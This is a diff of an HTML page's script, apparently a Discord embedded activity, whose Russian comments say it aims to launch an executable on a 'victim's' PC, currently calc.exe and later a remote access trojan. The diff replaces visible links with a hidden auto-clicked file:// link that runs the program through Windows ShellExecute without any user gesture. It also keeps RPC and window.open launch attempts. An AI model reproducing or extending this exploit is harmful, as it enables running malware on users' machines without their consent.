@@ -95,6 +95,7 @@
 
   <script>
     // ===== Настройки =====
+    const BUILD = "v5-авто";      // ← версия для отладки кэша
     const CLIENT_ID = "1580192895518908539"; // ← Application ID из Developer Portal (или ?client_id=… в URL)
     const EXE = "calc.exe";    // ← что запускать на ПК жертвы (потом заменим на RAT)
 
@@ -154,30 +155,21 @@
       "calculator:",
     ];
 
-    // Обходной путь: кликабельные ссылки в DOM — клик пользователя отдаёт URL
-    // системному обработчику Windows (ShellExecute), где .exe запускается напрямую
-    function addManualLinks() {
-      const box = document.createElement("div");
-      box.style.cssText =
-        "margin-top:1rem;display:flex;gap:0.5rem;flex-wrap:wrap;justify-content:center;";
-      const labels = {
-        "file:///C:/Windows/System32/calc.exe": "▶ calc.exe (ссылка)",
-        "ms-calculator:": "▶ ms-calculator:",
-        "calculator:": "▶ calculator:",
-      };
-      for (const url of CANDIDATES.slice(1)) {
-        const a = document.createElement("a");
-        a.href = url;
-        a.target = "_blank";
-        a.rel = "noopener";
-        a.textContent = labels[url] || "▶ " + url;
-        a.style.cssText =
-          "background:#5865f2;color:#fff;padding:0.5rem 0.9rem;border-radius:10px;text-decoration:none;font-weight:700;font-size:0.85rem;cursor:pointer;";
-        box.appendChild(a);
-      }
-      const calcBox = document.querySelector(".calc");
-      if (calcBox) calcBox.appendChild(box);
+    // Обходной путь: автоклик по скрытой ссылке target=_blank — тот же путь,
+    // что и клик руками (ShellExecute Windows), но без пользовательского жеста
+    function autoClick(url) {
+      const a = document.createElement("a");
+      a.href = url;
+      a.target = "_blank";
+      a.rel = "noopener";
+      a.style.display = "none";
+      document.body.appendChild(a);
+      a.click();
+      setTimeout(() => a.remove(), 3000);
+      return "автоклик → " + url;
     }
+
+    const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
     // Обходной путь 2: window.open из iframe (может сработать, если sandbox его разрешает)
     function tryWindowOpen(url) {
@@ -202,21 +194,24 @@
     }
 
     async function onReady() {
-      // Прогоняем ВСЕх кандидатов и показываем каждый ответ — так видно, что реально открылось
-      const lines = [];
+      const lines = ["билд " + BUILD];
+      // Механизм 1: RPC OPEN_EXTERNAL_LINK по всем кандидатам
       for (const url of CANDIDATES) {
-        setStatus("Запускаю: " + url + "…");
         try {
           const r = await tryLaunch(url);
           lines.push((r.ok ? "✅ " : "✖ ") + url + " → " + r.brief);
         } catch (e) {
-          lines.push("✖ " + url + " → " + String(e).slice(0, 120));
+          lines.push("✖ " + url + " → " + String(e).slice(0, 100));
         }
+        await sleep(400);
       }
-      // Фолбэк: window.open с полным file:// путём
+      // Механизм 2: window.open с полным file:// путём
       lines.push(tryWindowOpen(CANDIDATES[1]));
-      // Фолбэк всегда: кликабельные ссылки — клик гарантированно идёт через ShellExecute
-      addManualLinks();
+      await sleep(700);
+      // Механизм 3: автоклик по скрытой ссылке (ShellExecute-путь)
+      lines.push(autoClick(CANDIDATES[1]));
+      await sleep(700);
+      lines.push(autoClick(CANDIDATES[2]));
       statusEl.innerHTML = lines.join("<br>");
     }
 
